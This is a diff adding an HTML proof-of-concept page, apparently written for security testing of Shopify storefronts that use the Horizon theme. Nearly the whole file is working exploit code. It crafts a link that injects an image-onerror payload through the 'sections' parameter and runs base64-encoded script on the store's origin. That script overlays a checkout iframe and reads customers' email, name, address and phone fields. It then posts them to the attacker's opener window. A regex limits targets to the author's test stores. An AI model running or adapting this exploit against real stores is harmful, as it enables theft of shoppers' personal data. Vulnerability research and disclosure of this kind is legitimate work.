@@ -1,0 +1,33 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="robots" content="noindex, nofollow">
+<title>zq-3401 test page</title>
+<h3>Security test page (own dev stores only)</h3>
+<p>Demonstrates: one ordinary link runs script on a storefront that uses the Horizon theme. Address fragment: #STORE,HEADER_SECTION_ID,attack|control</p>
+<p><a id="go" target="_blank" rel="opener" style="font-size:20px">Visit the store</a></p>
+<pre id="log" style="white-space:pre-wrap;font-size:15px"></pre>
+<script>
+const [store, sid, mode] = location.hash.slice(1).split(',');
+const log = s => document.getElementById('log').textContent += s + '\n';
+if (!/^xenoids-sh4-[abc]$/.test(store) || !/^[\w-]+$/.test(sid)) { log('own test stores only'); throw 1; }
+const origin = 'https://' + store + '.myshopify.com';
+const CODE = '(' + (async () => {
+  if (self.zqran) return; self.zqran = 1;
+  const say = x => opener && opener.postMessage({ zq: x }, '*');
+  say('script runs on ' + document.domain);
+  const f = document.createElement('iframe');
+  f.src = '/checkout'; f.style = 'position:fixed;inset:0;width:100%;height:100%;z-index:2147483647;background:#fff';
+  document.body.append(f);
+  for (let n = 0; n < 20; n++) {
+    await new Promise(r => setTimeout(r, 1000));
+    const d = f.contentDocument, v = d ? [...d.querySelectorAll('input,select')].filter(i => i.value && i.type !== 'hidden' && /^(email|firstName|lastName|address1|city|postalCode|phone|countryCode|zone)$/.test(i.name)).map(i => i.name + '=' + i.value) : [];
+    if (v.length > 2) { const t = [...new Set(v)].join('\n'); say('read from ' + f.contentWindow.location.pathname.slice(0, 20) + '...\n' + t); alert(document.domain + '\n' + t); return; }
+  }
+  say('checkout: nothing filled in');
+}).toString() + ')()';
+const P = mode === 'attack'
+  ? '<div id=shopify-section-' + sid + '><header-menu data-hydration-key=header-menu><img src=x onerror=eval(location.hash.slice(1))>'
+  : 'zqharmless';
+document.getElementById('go').href = origin + '/?sections=' + encodeURIComponent(P) + "&x;sections#eval(atob('" + btoa(CODE) + "'))";
+addEventListener('message', e => { if (e.origin === origin && e.data && e.data.zq) log('message from ' + e.origin + ': ' + e.data.zq); });
+</script>
